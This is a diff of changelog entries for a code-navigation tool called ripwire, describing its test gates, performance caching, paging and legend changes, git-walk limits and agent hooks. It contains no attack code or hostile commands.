+**Four things the gate deliberately does not assert, each disclosed in its own header.** It does not assert a
+regex *refusal* over MCP — no MCP verb takes a regex at all (`grep` is literal-only), so the HTTP leg asserts
+transport safety instead: a bomb-shaped pattern answers a structured empty and a **positive control** proves
+the tree really was scanned, because without one an empty answer is indistinguishable from a dead scan. It does
+not arm the bare-stdio edit escape: `ripwire --mcp` with no startup root runs the `assumedRoot` tier, which the
+edit pin's own gate never enters, so an off-workspace edit succeeds there — a real finding, filed, and a
+proposed spec, but a permanently red row is an issue tracker and not a gate. It does not conflate the two caps:
+HTTP refuses past 8 MiB and stdio past 32 MiB, so a 9 MiB *stdio* line is inside the shipped bound, served,
+and correctly not an attack row. And it does not assert "pargates green" from inside itself, because
+`test/pargates.py` runs every top-level `test/*.sh` — a gate that ran it would re-enter without bound; the two
+legs a gate cannot own (pargates, ASan) are SKIPped with the reason named rather than pretended.
+
+The gate is test-only: no `src/` file changes, and the five fixes it pins are unchanged by it.
+
+**Two repo-wide sweep gates in the base suite flagged this lane's new files, and both were this lane's defect
+— not their false positives.** `nulbytecheck` arm (a) asserts every tracked non-binary file is NUL-free, and
+`test/fixtures/audit-reef/minimal.docx` is a real OOXML zip, so it carries NULs by construction; the fixture is
+required by the spec (`spec.md:59`, "a `.docx`"), so the file stays and the `.docx` extension joins
+`BINARY_EXTENSIONS` with its reason — the same treatment `present/ripwire-showcase.pptx` already gets, and the
+row is honest because arm (c) re-checks that an allowlisted extension is backed by a real tracked file.
+`gitenvhermeticcheck` arm (D) sweeps every gate that runs `git init` (187 of them) for a
+`test/lib/clean-env.sh` source, because `git -C DIR` does not override `GIT_DIR`/`GIT_WORK_TREE`/`GIT_INDEX_FILE`
+— and this gate builds three throwaway repos. It now sources the shared clearing before setting anything, which
+was measured rather than assumed: under a hostile `GIT_DIR`, the shipped gate passes every arm while a copy with
+that one line stripped drops to **six** A4 failures (`git init` lands in the foreign repo, so the fixture index
+comes up empty and ownership comes back 0 rows). Both were red at lane head, green at base `50bc05e84`, and the
+red did not come from this gate's own assertions — it came from two meta-gates doing their job.
+
+### Fixed — a deeply nested shell script no longer crashes `--quality-delta`
+
+The shell lexer and parser behind the Bash defect-shape facets recursed without a bound on subshells, brace groups, `if` and quote/substitution nesting; a test script 5,000 levels deep ended the run on SIGSEGV. One nesting budget (64 levels) now covers the lexer and the parser; a script that reaches it is cut there, and the run says so with `shell_cut=N` on the `<quality-delta>` root (and `"shell_cut"` in `--json`): N shell files whose parse stopped there; such a file's Bash defect-shape scan is discarded whole, so defect-shape judged no line of it. The old silent 40-level substitution cap is gone. New gate `test/shellnestcheck.sh` (generated scripts, never committed).
+
+### Fixed — `--situ` says how many commits its co-change section left out as bulk
+
+`--situ`'s section [3] mines co-change from the last 18 months of commits, and a commit that touched more than 30 indexed files is left out so that a mass rename or a vendored-tree drop does not couple every file to every other. Nothing said so. `commits=` counted only the commits that were kept, and a window whose every commit was over the cut printed "no git history reached it", which is false: the history was there, and the cut took all of it.
+
+The [3] header now carries `bulk_skipped="N"` when the cut removed N commits, and the MCP `situational_awareness` twin carries `"cochange_bulk_skipped":N`. Both are absent when nothing was cut, so a report without a bulk commit is byte-identical. When the cut removed every commit, the empty line names the cut instead of missing history. `--pack-task`'s `<partners>` block uses the same spelling for the same cut (#786). `gitCommitFileSets` takes an optional `CommitWindowCensus`, which the commit-count miner already took.
+
+`--handoff` reads the same facts and does not show the count yet. Its `<heuristic>` element would need a new legend-registered attribute.
+
+Gate: `test/situbulkcheck.sh`, on three generated repositories: a 31-file commit beside a 30-file one (only the 31-file one is cut), a window that is all bulk, and a window with no bulk commit.
+
+### Changed — `--situ` names what you changed before what depends on it
+
+The default `--situ` (the git-diff form) now opens with a `changed:` block: one row per edited function,
+`path:first-last name`, followed by up to 3 direct-caller files outside the diff after `←` (`+K (--callers=NAME)`
+when there are more). A file whose edit could not be located in a function (module-level edit, deletion) is one
+`(whole file: N symbols)` row. Past 8 rows the block ends `+N more: --situ --limit=M`. A `last commit:` line
+names HEAD's sha, subject and files, because an edit that is already committed is outside a diff vs HEAD;
+`--pr-context=HEAD~1` covers both. A parentless HEAD (a root commit, a shallow clone's boundary) prints no such
+line; a `git log` that fails prints `last commit: unread (git log exit N)` instead. An explicit `--situ=FILES` list prints neither block, since it already names its files.
+Before this, the report gave only a count (`2 changed file(s)`, `changed_symbols=2`). On the VERB-AUDIT-2 cells
+the changed files were named on 0 of 4 repos (jq, vscode, zed, cockroach), so the agent's next calls were
+a `git diff` file listing and a grep. The MCP `situ` tool is unchanged: it already lists `changed_files`.
+
+### Changed — a paged `--for` page 1 obeys the budget_bytes= it states
+
+Page 1 of a default `--for` answer said `budget_bytes="7500"`, but that number was the ranked payload's target, measured before rows
+became lines. Nothing held the page to it, and every DEV answer that stated it served more (median 14.6 KB: a 12,000 B row page plus
+the legend, which no page counted).
+
+Now (SIZE-PAGE, src/forpagebudgetswitch.h, src/forpages.h, src/verbs_for.h), on a PAGED answer the root's `budget_bytes=` (where the
+answer states one) is a cap on EVERYTHING page 1 serves: root, rows (as lines), legend and the question-sites block. The full legend
+reads it so. The cap is the page 1 the answer is served without it, so page 1 keeps every row it served before; rows past it are on
+the next page, by the root's next=. Page 1 grows only by the cap's own digits (`7500` -> `14468`: +1 B); an answer served whole is
+unchanged.
+
+A cap below today's page 1 was measured and is not the default: 95 % lost 4 items on S1+MF1, 80 % lost 24 over DEV, and a fixed
+7,500 B lost 80 on S1 (they cut the rows θ5's refill serves). `RIPWIRE_PAGE_BUDGET=0` turns the cap off (byte-identical to the answer
+before it). `1-100` serves that percent and a larger number serves that many bytes; both are measurement arms, and a cap no cut fits
+states the first cut's size. `--version` names `pagebudget=on|off`. New gate `test/pagebudgetcheck.sh`.
+
+### Changed — the agent skills' SKILL.md bodies are 14% shorter, with routing unchanged
+
+The 17 shipped skills were rewritten against Anthropic's current Agent Skills guidance. Bodies, which load when a skill triggers, went from 47,243 to 40,466 bytes, and every skill is shorter. Descriptions, which load in every session, went from 5,461 to 5,339 bytes. The 13 reference files over 100 lines gained a contents line (+3,787 bytes in all). No skill was added, removed or renamed. Every command a body spells was run against the binary.
+
+Routing was measured before any edit, on the 282-row labelled corpus `test/skillevalfix/prompts.tsv`, which this round left unchanged:
+
+- Lexical `--eval-skills` `bm25-desc` hit@1: 147 of 214 before and after.
+- Blind model raters, given only the descriptions: Haiku 208 and 207 of 214 on two runs before, 208 after. Sonnet 204 and 208 before, 207 after.
+- Over two runs per model, pass^2 (rows right in both runs) is unchanged: Haiku 207 of 214, Sonnet 204 of 214. Balanced accuracy, which weighs the 68 negatives equally with the 214 positives, is 0.974–0.986 per run after, against 0.977–0.986 before.
+- A stricter variant, with no second person and no cross-skill pointers, was measured against a rule written in advance and rejected. Sonnet fired on 2 negatives in each run, and Haiku's pass^2 fell by 2.
+
+`claude -p` was not signed in on the measuring machine, so the raters were Claude Code subagents pinned to a model. Their context listed the old descriptions, which can only favour the before arm. The method, the packets and every answer file are in `bench/skillrater/results/2026-11-26/`. `bench/skillsize.py` measures the three tiers, and `bench/skillrater/passk.py` scores pass^k and balanced accuracy. `test/skillshapecheck.sh` keeps every body under 500 lines and gives every reference over 100 lines a contents line. Each of those rules is proven to fail on a planted copy.
+
+### Changed — a served `--for` builds the question-independent part of the narrow value index once per call, not three times
+
+A `--for` builds the narrow value index (the slot splice's `slot_by=` / `slot_fields=`, the by-bind file rows and the bind ranking each build one), and each build walked every reference of the model and resolved every slot store, registrar argument and slot call again, although only the values that name one of the shown functions read the question. On the model the warm snapshot identifies, the empty question's narrow index is now built once per process, on the first use, and each question copies it and adds its own named values. Any other model (an `--ignore-tests` filter, `--no-cache`, `RIPWIRE_NO_VERBFS=1`) builds as before. Every answer is byte-identical; in a plain (non-release) build every derived index is also checked equal to a fresh one. `RIPWIRE_STATS=1` prints one `[valueref] narrow_base=` line per narrow index. New gate `test/slotbasecheck.sh`.
+
+### Changed — a served `--for` no longer rebuilds the registrar index and the `#include` adjacency on every call
+
+On a warm, served `--for`, two splices of the compact answer rebuilt an index over the whole model for every question: the registrar index behind `<reg>` rows (every registry key with its registration sites, consumers and cut re-export names) and the C-family `#include` adjacency the slot join walks to decide whether a header's `static` is visible from a file. Neither reads the question. Each is now kept in its own record in the cache directory (`ripwire-verbfs-<rootKey>-{regindex,slotjoin}-*.bin`), keyed on the identity under which the warm snapshot serves the model itself (the build's source identity, every option and `RIPWIRE_*` variable, and the content hash of every crawled file), and served only to that model; anything else builds as before, and a build that read a file outside the tree is not kept. Every answer is byte-identical. Measured on an M5 Pro against lane 5b (d76c740fb, Release, no PGO, n=5 interleaved, medians, served warm `--for`): llvm-project 3.85 → 3.52 s (user 3.70 → 3.38 s; the two splices 408 → 142 sampled ms), vscode 0.90 → 0.88 s, envoy 0.63 → 0.61 s; the warm map, peak RSS and every answer are unchanged. The cache grows by 0.8 MB on llvm-project and 72 bytes on vscode and envoy. In a plain (non-release) build every served index is also rebuilt and checked equal, so a later change that edits the model after ingest cannot serve a stale one unnoticed. Armed only where the warm snapshot is; `RIPWIRE_NO_VERBFS=1` turns it off; `RIPWIRE_STATS=1` prints one `[verbfs] slotreg` line per index. New gate `test/slotregcheck.sh`.
+
+### Changed — `--stray-content` skips the call-graph build it never reads
+
+`--stray-content` answers from git: `crossref::computeStrayContent` takes the root and the ref filter. Its `--abi` and `--plan` modes read the ingest as well, but `runCrossRef` passes the call graph to none of the three. A run where `--stray-content` wins dispatch and no modifier reads the graph (`--pin-census`, `--metrics`, `--for`, `--exemplar`, `--pack-signatures`, `--from-trace`, `--run-trace`, `--pack-task`) now skips `buildGraph`, the same skip `--deps` and `--arch` already take. The output does not change: `test/straynographcheck.sh` compares stdout and the exit code against the same call with `--metrics`, which still builds the graph, for the bare sweep, the `=SUBSTR` filter, `--abi`, `--plan` and a filter that matches no ref. It also checks that a skipped run neither stores a graph in the warm snapshot nor drops one that a `--callers` run stored.
+
+### Changed — five case-insensitive and token-scan sites use the strkern kernels
+
+`rw::strkern::ciFindLiteral( hay, needleLowered, from )` is the ASCII case-insensitive twin of `rw::strkern::find`: the same first-and-last-byte loop over a case-folded block, NEON, AVX2 and a portable scalar twin, returning exactly what a `tolower` copy followed by `find` returns (bytes at or above 0x80 are never folded). Five sites now call it instead of lowering a copy of the text per call: the LSP `workspace/symbol` name match, the handler-shape stub-phrase count, the HTML section parser's `findLower` and `startsWithLower`, and the doc-drift `findNoCase`; the clone tokenizer also classifies bytes from a table and skips comments with `memchr` / `strkern::find`. Output is byte-identical at every site. Each site alone runs 1.1-20x faster (for example `findLower` 0.05x and `findNoCase` 0.06x of the old time); whole-verb CPU on vscode and envoy moves by at most a few percent, because these scans are a small part of each verb.
+
+### Changed — `--quality-delta`'s tangle kind gates a new, crossing or growing tangle
+
+`tangle` was report-only. A row now gates (exit 2) when the function is new at tangle 6.0 or more, crossed 6.0, or its score grew against the range base while over 6.0; a moved body and test code never gate, and a row an input rose on while the score held stays `sev="minor"`. The best-since-tag ratchet is now a facet (`ratchet=`) on those rows, not a row of its own, so a function that only sits above its tag best no longer prints. Replayed on the 20 merges before 8861b0d4d (tangle kind, range form): main gated 0 rows; this gates 9 over 5 PRs, every one a function that crossed or grew in its own PR (#702 `runLsp` 2.1→11.0, eight growth rows of a tenth or more), and the four rows on functions that did not grow in their PR print nothing. What it does not mean: a function already over 6.0 that the change leaves no worse never gates. Method and table: `docs/EVALS.md`, the thirteen kinds.
+
+### Changed — `--for` page 1 now lists where the question's own words occur, by default (θ11)
+
+Page 1 of a `--for` answer (CLI and the MCP `for` tool) now ends with a short question-sites block inside its root: for each
+name, option or rare word the question spells, every `path:line` it occurs on, as a grep would list them, in at most 1,000 B
+outside `est_tokens` and any budget. It saves the follow-on grep an agent would otherwise run. The block was added behind
+`RIPWIRE_THETA11=1` in #746; it is now on by default, after an offline measurement on this branch over seven question sets
+(S1, MF1, LD, NL1, NL1H, NL2, NL3) lost no item and removed about 0.33 follow-on calls per question.
+`RIPWIRE_THETA11=0` turns it off, and the answer is then byte-identical to the one served before the block existed.
+`--version` names the posture as `qsites=on` or `qsites=off`. The block no longer prints a newline: like the rest of the page,
+it is minified XML with no newline outside CDATA. JSON, columnar and candidate output never carry it. The offline measurement
+(no model calls) is in the pull request; the follow-on calls it removes are a grep-coverage proxy, not a live count.
+
+### Added — `RIPWIRE_BODIES_EDIT`: an edit task's top-file bodies become act ranges (default off)
+
+With `RIPWIRE_BODIES_EDIT` set (and neither `--bodies=` nor `RIPWIRE_BODY_POINTERS` given), a `--for` task that reads as an edit (its first word an edit verb, after an optional `scope:` prefix) serves page 1 with every body in its top file — the act line's first path; a page without an act line is served as it is — as a lean `<skip p= n= l= e=/>` row in place, and adds each `P:L-E` to `<act read=>`. Bodies in other files stay inline. The page ends where it ended, its root says `body_form="edit"`, and one legend comment defines the form. Why: on 141 recorded Claude Code sessions the agent Read the file before editing every time a delivered body sat in the file it edited, so that body was carried twice for the rest of the session. The default answer is unchanged byte for byte. Gate: `test/bodyeditcheck.sh`.
+
+### Changed — the Claude Code edit line of the use-when blurb
+
+The line no longer tells the agent to edit a delivered body "directly" without a Read: it says the body's text can be Edit's `old_string`, and that when the Edit tool needs a prior Read, a ranged Read of `l`..`e` is enough.
+
+### Changed — the Codex SessionStart primer no longer repeats a block already in AGENTS.md
+
+The Claude Code primer stopped repeating a CLAUDE.md block earlier in this release (#744); the Codex primer (`skills/install.sh
+--codex --hook`) still sent `ripwire wrap codex`'s block a second time when that block was already pasted into an AGENTS.md
+Codex loads. It now stays silent when the global AGENTS.md (or an AGENTS.override.md with text in it) in `${CODEX_HOME:-~/.codex}`, or the
+file Codex takes in each directory from the Git root down to the working directory, holds the block word for word;
+project files count only for a project the user config.toml marks `trust_level = "trusted"` (the working directory's own
+entry first, the Git root's only when it has none, as Codex resolves it), since Codex loads none for an untrusted one, and
+not at all when another config layer (system, managed, a profile or the project's) mentions project trust, when a
+config file holds a TOML multi-line string, or when a trust entry is spelled in a way the hook does not read. The
+match follows Codex's documented discovery conservatively: an AGENTS.override.md beside a project file wins over it even when empty, a file above
+the Git root does not count, nor does one that ends past the 32 KiB `project_doc_max_bytes` default (the global file
+counted), and a `config.toml` (system `/etc/codex`, user, profile or project) naming `project_doc_max_bytes`, `project_doc_fallback_filenames` or `project_root_markers`
+keeps the primer. A block that is absent, older or edited still gets the current one, unchanged from before.
+`test/hookcheck.sh` (3i7) holds each case.
+
+### Changed — the default `--for` page 1 carries a core legend and more rows
+
+Page 1 of a default (CLI, no `--legend=`) `--for` answer used to end with the whole document legend, about 3 KB and 29 % of the page. It now keeps the core: the first (schema) comment, cut at a `; ` clause boundary to at most 1 KiB, ending in a pointer to the full legend (`--legend=last`, the same answer-first pages with today's legend), plus one short comment that defines every paging and act attribute the page carries (`page=` `pages=` `withheld_bytes=` `continued=` `deferred=` `next=` `root=` `at=`, the act line's `read=`, and demote). The bytes this frees go to the next `<tail>` rows, so page 1 holds more rows and is never larger than the full-legend page 1. The row-line clauses stay. A one-page default answer carries the core legend too. `--legend=last` and `--legend=compact` (the same pages with the whole legend), `--legend=full` (the long prose form), `--legend=first` (legend first, unpaged), `--page-bytes=0`, the MCP server and `RIPWIRE_NO_CORE_LEGEND=1` keep the whole legend. A spelled posture is named in every page's `next=` (`--legend=last`, `--legend=compact` and `--legend=dict` page the same answer and page on with `--legend=compact`), so each page is cut under the legend page 1 was cut under; the default `next=` is unchanged. `--legend=dict` carries no core either, but it is its own posture: where it applies it replaces the prose legend with a pointer to `--legend-dict`; a `--for` answer is not reduced by it, so `--for --legend=dict` is served byte-identical to `--legend=compact`. This is the loop's θ5 (PLAN_071 §1.5). Offline on the in-sample sets it moved complete/partial/wrong from 165/86/7 to 168/83/7, with page-1 bytes down and no located item lost. New gate `test/corelegendcheck.sh`; gates that pin the in-page definition contract run with `RIPWIRE_NO_CORE_LEGEND=1`.
+
+### Changed — the workflow text asks for the user's question as asked
+
+The `--for` line in the workflow text, the README block and the orient skills now reads `--for='<the question word for word, each ' as '\''>'` instead of asking for the question or task "in your own words" — single quotes, with each apostrophe written as `'\''`, so a backtick or `$` in the question stays inert instead of running in the shell; the line for a change stays as it was.
+
+### Changed — a served `--for` no longer re-reads the corpus: the literal scan, the clone pass and the manifest probe answer from a per-index record
+
+On a warm, served `--for`, three passes used to repeat their file-system work on every call: the literal scan read every indexed file, `findClones` re-read every file holding a shared clone key, and the manifest probe `symlink_status`'d three names in every directory. Each now consults its own record in the cache directory (`ripwire-verbfs-<rootKey>-{grep,clones,dirs}-*.bin`) and does the old work only for what the record cannot vouch for: a per-file trigram Bloom filter (a file is skipped only when no pattern of the scan can occur in it and its stat signature is unchanged), the clone groups of an unchanged input digest whose read files are unchanged, and a directory's entry kinds while its own lstat signature is unchanged (links are always probed live). Every answer is byte-identical. Measured on an M5 Pro against fec2ab27c (Release, no PGO, n=5 interleaved, medians): llvm-project 5.02 → 4.00 s (sys 18.6 → 6.6 s; files opened per call 101,664 → 10,416), vscode 1.12 → 0.93 s, envoy 0.80 → 0.67 s; the warm map is unchanged. The cache grows by 70 MB on llvm-project. Armed only where the warm snapshot is (a cached single-root run); `RIPWIRE_NO_VERBFS=1` turns it off; `RIPWIRE_STATS=1` prints one `[verbfs]` line per pass. New gate `test/verbfscheck.sh`.
+
+### Changed — the git history walk stops when git goes quiet, not when a 20 s clock runs out, and slow walks are logged
+
+The history walk behind `churn=`/`amp=` (and `--cochange`, `--owners`, `--hotspots`, `--rank-by=churn*`, `--situ`,
+`--quality-delta`'s short-horizon churn) used to be cut by a 20 s TOTAL wall clock. On a busy machine that clock landed on a
+different commit each run, so two runs of one question could differ (this repository's 10 K-commit window walks in 0.5 s idle
+and was cut at 1.4-3 K commits under eight background-priority copies; #961). The walk is now cut only when git writes nothing
+for 20 s (`RIPWIRE_GIT_WALK_SILENCE_SECONDS`); a git that keeps writing, however slowly, is read to the end, so both runs agree.
+A git that keeps streaming still ends at a total backstop, now 90 s (`RIPWIRE_GIT_WALK_SECONDS`, was the 20 s clock), and the
+200 K commit cap is unchanged. 90 s rather than longer because nothing runs the walk in the background: the caller waits for it,
+and an agent's tool call has its own timeout (Claude Code's Bash tool: 120 s), past which a killed run stores nothing.
+
+Each cut says which limit fired: a silence cut says git wrote nothing for 20 s; only a backstop cut still says its prefix moves
+with machine load, so two runs can differ. A walk that runs longer than 30 s (`RIPWIRE_GIT_WALK_LOG_SECONDS`, 0 = every walk)
+appends a `running` line to `gitwalk.log` in the per-user cache directory the moment it crosses that, and an end line when it ends —
+start and end (UTC), seconds, commits, outcome, root, which walk, longest silence — so a `running` line with no end line is a run
+that was killed mid-walk (an agent's tool timeout used to leave no trace). The log rotates to `.1` past 1 MiB. When stderr is a
+terminal, and only then, a person also sees `ripwire: reading git history… 41,200 commits, 30 s` every 10 s, overwritten in place and
+blanked at the end; agents, pipes and MCP hosts see nothing. Neither changes stdout or the exit code. Gate: `test/walksilencecheck.sh`.
+
+### Changed — a warm `--for` starts one git process instead of seven
+
+A warm `--for` used to ask git seven questions on every call: the dirty-tree check plus six small answers (the HEAD commit,
+asked twice, its time, the history window's boundary, the top level and whether the clone is shallow). The six small
+answers are now kept in a small record in the cache directory, `ripwire-qstamp-*.bin`, and reused while the files git
+reads for them are unchanged. The key is a content digest of HEAD, the branch ref, `packed-refs`, `shallow`, grafts,
+alternates, every config file git reports reading, the `.git` file or directory chain, and the environment git depends on.
+Any other `GIT_*` setting (inert ones such as `GIT_EDITOR` and `GIT_PAGER` aside), a config `include`, replace refs or the
+reftable backend skip the record, and git is asked exactly as before. The dirty-tree check still runs on every call. It
+now starts beside the snapshot load instead of after it, but only when every file the run writes is outside the work tree.
+The output is byte-identical. Measured on a warm `--for` (Apple M5 Pro, Release build, median of 5): envoy 0.79 s → 0.68 s,
+vscode 1.15 s → 1.00 s, llvm-project 5.30 s → 4.82 s. The flagless map is unchanged. `test/c1stampcheck.sh` covers the
+process count and each invalidation: a commit, a branch switch, `pack-refs`, a config change, shallow on and off, a
+detached HEAD, a worktree, `HOME`, `GIT_DIR` and a damaged record.
+
+### Changed — a served warm run no longer re-reads every file the call graph was resolved from
+
+A warm run that serves the stored call graph first checks that every file the resolver read outside the parse cache still says what it said. Until now it re-read and digested each of those files, one after another, on every call: 7,838 files on llvm-project (mostly headers the C++ contract checks read), 1,123 on envoy, 243 on vscode.
+
+Each such file's stat signature (device, inode, size, modification and change times) is now stored beside what its read answered, and only when it was settled: both times at least 2 seconds older than the run that recorded it, the same rule the parse cache and the crawl replay already use. A later run skips the read when the signature is unchanged, and reads and compares exactly as before otherwise: a file that moved in any way, one recorded inside the 2-second window, one that is gone or newly present, and every read that found nothing. A changed file still refuses the stored graph, and the answer is the one a `--no-cache` run gives.
+
+Measured on an Apple M-series machine, Release build, served warm `--for` and warm map, 5 interleaved runs each against the previous build: the check itself went from 119 ms to 6 ms on llvm-project, 13.7 ms to 2.5 ms on envoy and 3.0 ms to 0.7 ms on vscode. Wall time on llvm-project went from 5.015 s to 4.913 s for `--for` and from 1.079 s to 0.978 s for the map. On envoy and vscode the change is within a few milliseconds. Every output was byte-identical to the previous build's and to `--no-cache`.
+
+`RIPWIRE_STATS=1` now prints one `[warmsnap] deps rows= read= probed= skipped=` line per check. The warm snapshot's format version moves from 6 to 7, so the first run after upgrading rebuilds its snapshot once. Gate: `test/depsrereadcheck.sh`.
+
+### Fixed — from a fresh cache, the second call is served from the warm snapshot
+
+On a fresh cache, the first call has to parse every file, and the call after it should then be served from the warm snapshot. On llvm-project it was not. Calls 1, 2 and 3 all rebuilt the model and the call graph, and only call 4 was served. That is two extra 24–32 s calls before the first fast one. vscode and envoy waited one extra call.
+
+There were two causes:
+
+- **The first call did not store the model or the call graph.** A run that re-parses files is usually the run after an edit, and the next edit would make what it stored useless, so such a run stores neither. The first call on a fresh cache re-parses every file only because there is no cache yet, and that rule caught it too. A run that started with no parse cache now stores the model and the call graph as well as the crawl. A run after an edit still does not.
+- **On llvm-project, the second call also counted as a re-parse.** Five test sources contain a NUL byte, and the first run skipped them before taking their content hash. The second run then found them changed, re-read them, and rewrote the whole 840 MB parse cache. The hash is now taken first, so the second run re-reads nothing and writes nothing.
+
+`RIPWIRE_SNAPSHOT_STATS=1` now ends with `unsaved_why=ok|racy|reparsed`. It says why something this run built was not stored for the next run:
+
+- `racy`: a file was too new to trust its timestamp;
+- `reparsed`: the run re-parsed files after an edit.
+
+Output is byte-identical to `--no-cache` on every call. Gates: `test/warmsnapcheck.sh` arm N, and `test/savecachecheck.sh` arm (w6).
+
+Measured on an Apple M-series machine, Release builds of this change and of its base, one fresh cache per sequence, n=1, on a busy machine (load average 20-54), so the times are indicative only. Wall seconds for calls 1, 2, 3 and 4:
+
+| tree | command | before | after |
+| --- | --- | --- | --- |
+| llvm-project | `--whereis=SelectionDAG` | 59.97, 63.28, 55.11, 6.75 | 43.34, 3.16, 3.30, 3.48 |
+| llvm-project | map | 74.43, 29.87, 26.50, 1.34 | 39.71, 1.28, 1.14, 1.25 |
+| envoy | `--for` | 9.39, 3.31, 0.72, 0.72 | 9.22, 1.33, 0.78, 0.91 |
+| envoy | map | 6.41, 4.25, 0.26, 0.23 | 6.95, 0.23, 0.28, 0.27 |
+
+Every call printed the same bytes before and after.
+
+### Changed — `--whereis` skips the call-graph build it never reads
+
+`--whereis` answers from the index (the `@FILE:LINE` seed, HEAD's def sites, the near-miss) and from the repository's refs, a git blob scan. It never read the call graph, but every run that was not served from the warm snapshot built one and threw it away. It now joins `--deps` and `--arch` in the verbs that skip the build when they are the dispatch winner and no modifier reads the graph (`--pin-census`, `--metrics`, `--for`, `--exemplar` and the signature emitters still keep it). The answer is unchanged byte for byte. A run that skips the build stores no graph in the warm snapshot, so the next graph verb builds its own and does not serve an empty one. The MCP `whereis` verb is not changed: it answers from the server's shared index.
+
+Measured on a loaded machine (load1 24–28, not a quiet window), Release+LTO, a fresh cache directory per run, first and second `--whereis` call: on llvm-project (`SelectionDAG`, n=1), 54.71 s and 41.33 s before (main 5f4b50415, two merges behind, so not a pure A/B; MEASURE-M5 had 31.7–34.0 s and 23.4–24.9 s for it on a quiet machine) and 21.05 s and 7.56 s after, with peak RSS 3,903 and 3,256 MiB before and 2,304 and 1,677 MiB after; on envoy (`ConnectionManagerImpl`, median of n=3), 5.38 s and 2.58 s before and 3.22 s and 1.12 s after. Every run printed the same bytes. The fourth call, served from the snapshot, was not re-timed, and these numbers are not a quiet-window measurement.
+
+`test/whereisnographcheck.sh` holds the skip: for a class, a free function, a method, a macro, a branch-only function, a name HEAD deleted (`--with-history`), an `@FILE:LINE` seed and a zero, `--whereis` prints no graph phase and the same bytes as a graph-built run; a graph verb, a graph verb that outranks `--whereis`, and `--pin-census` still build; and a warm snapshot written by `--whereis` neither serves an absent graph nor drops a stored one.
+
+### Changed — a Claude Code install now registers the session-start workflow hook by default
+
+`skills/install.sh` now registers `hooks/ripwire-workflow.sh` for Claude Code without a flag, and so does the one-line
+installer when it activates the skills for Claude Code. The hook adds the README's workflow text to each new, cleared or
+compacted session. It is advisory only, records nothing, and touches no other client. Before, it needed `--hook-workflow`.
+
+- Skip it at install: `--no-hook-workflow`, or `RIPWIRE_NO_WORKFLOW_HOOK=1` with the one-line installer.
+- Turn it off later: `RIPWIRE_WORKFLOW_HOOK=0`. Remove it: INSTALL.md's hook strip.
+- `--hook-workflow` still registers this hook alone. The advisory hooks still need `--hook`.
+- A plain install now writes this one entry to Claude Code's `settings.json`. Without `jq` it skips the hook and says so.
+- An existing install changes only when you run the installer again.
+
+Why: with the text, the agent's first ripwire command fit the question more often (docs/EVALS.md, "Session-start workflow
+text"). No token saving is claimed.
+
+### Added — a session-start workflow text, in the README and as a Claude Code SessionStart hook
+
+The README now asks people to start each coding session by giving their agent a short workflow text (which `ripwire`
+command answers which kind of question, run before opening any file). `skills/install.sh` registers
+`hooks/ripwire-workflow.sh`, a SessionStart hook that adds the same text to each new, cleared or compacted Claude Code
+session, by default (`--no-hook-workflow` skips it); `RIPWIRE_WORKFLOW_HOOK=0` turns it off.
+The text lives once, in `hooks/ripwire-workflow.md`; `test/workflowhookcheck.sh` keeps the README block and the hook's output
+byte-identical to it. Measured (docs/EVALS.md, "Session-start workflow text"): the agent's first ripwire command fit the
+question more often with the text (95 % against 58 %, 19 tasks, one model); the token effect is not resolved, and none is claimed.
+
+The text also carries two more lines: before writing a new function, helper or test, run `ripwire . --exemplar="<what it does>"`
+and reuse or imitate what it names; after changing a function's signature or behaviour, run `ripwire . --edit-check=X` to see
+the callers it now breaks (it compares the symbol with git HEAD, so before the edit it reports `unchanged`).
+`test/workflowhookcheck.sh` asserts both lines in every copy. Not yet measured; no token effect is claimed.
+
+### Fixed — the cross-platform byte-diff no longer depends on how loaded the runner is
+
+`scripts/ci-xplat-outputs.sh` runs one fixed verb set over one committed fixture on Windows and on Linux and diffs the bytes — the strongest check this project has on its Windows binary. Two runs of the *same* binary could differ, in `churn=`/`amp=`, with no platform difference behind it.
+
+The script's header had the reasoning half right: the churn **window** is anchored to HEAD's commit date, so which commits *count* does not move. But a separate **wall-clock budget** decides how far the walk *gets*. Measured on a loaded runner, it reached **9,927 commits in one run and 9,941 in the other** — out of 9,942, so cut just short both times and at different points. One side then carried the `history_unread=1` clause the other did not. It reddened `windows-package` and `xplat-diff` on a train PR that had nothing to do with it, which is the real cost: a disclosed-nondeterminism red reads as the PR's fault.
+
+The script now exports `RIPWIRE_GIT_WALK_COMMITS`, which the tool's own legend describes as bounding the walk "by a commit count instead, which cuts at the same commit on every machine and is served as a floor". **The value has to exceed the repository's commit count, and that is the subtlety:** a bound *below* it is perfectly deterministic and useless here — measured at 5,000 on this 9,942-commit repository, every answer carries `history_unread=1` and no `churn=` at all, so the diff would pass while comparing nothing about the git miner, one of the five subsystems the script exists to compare. A bound *above* it cuts at every commit on both platforms: measured at 20,000 and 100,000, `churn=` is present and byte-identical to the unbounded run.
+
+So this is a strengthening, not a relaxation: a cut that moved with load is replaced by one that cannot move, and the data it compares is kept. A guard fails the script loudly if the bound ever stops exceeding the history, rather than letting it degrade quietly into a floor.
+
+**Correction (same day): the commit cap alone did not fix it; the clock did.** The two walk budgets in `src/gitmine.h` are independent, and `kGitWalkMaxCommits` is already `200'000` — exactly the value the script exports — so on a ~10,000-commit repository the cap never binds and exporting it changed nothing. The budget that was cutting is `kGitWalkMaxSeconds = 20`, which nothing set. Measured on one job across two heads: `after the newest 9963 commits` vs `9904`, then `9996` vs `9981` — still cut, still at different points, with the cap in force. The script now also exports `RIPWIRE_GIT_WALK_SECONDS=0`, which `gitWalkBudgetValue` documents as "no limit", so the walk **completes** and no output carries `history_unread` at all. The cap line stays because a cap *below* the history silently empties `churn=` (measured at 5,000 here) and its guard is what stops that passing unnoticed — but the guard never caught this flake, since 200,000 > 10,000 passes trivially. Found by the `lane/delivery-meter` session after three heads in a row still failed the job.
+
+### Changed — the versions this release moves, stated once
+
+The legend dictionary: `dictv=` 6c4aa81a81163d18 (0.7.0, 1,320 entries) → 85479e9005fe39a8, entries 1,389, 176,584 B (`ripwire --legend-dict=tiers`, the `full` row, read at the cut from a build of this release's source). The core tier is unchanged: `have=6458b8da5fccacc6` (13 entries).
+
+The cache keys: `kParserVer` 342 → 364 (rich file tag 365) and `kCacheVersion` 54 → 58, so every cache written by an older binary is refused and rebuilt once; the quality snapshot scheme moves 38 → 44 and the quality churn cache scheme 5 → 6, so a quality snapshot taken by an older binary is not used.
+
 ## [0.7.0] — 2026-11-23
 
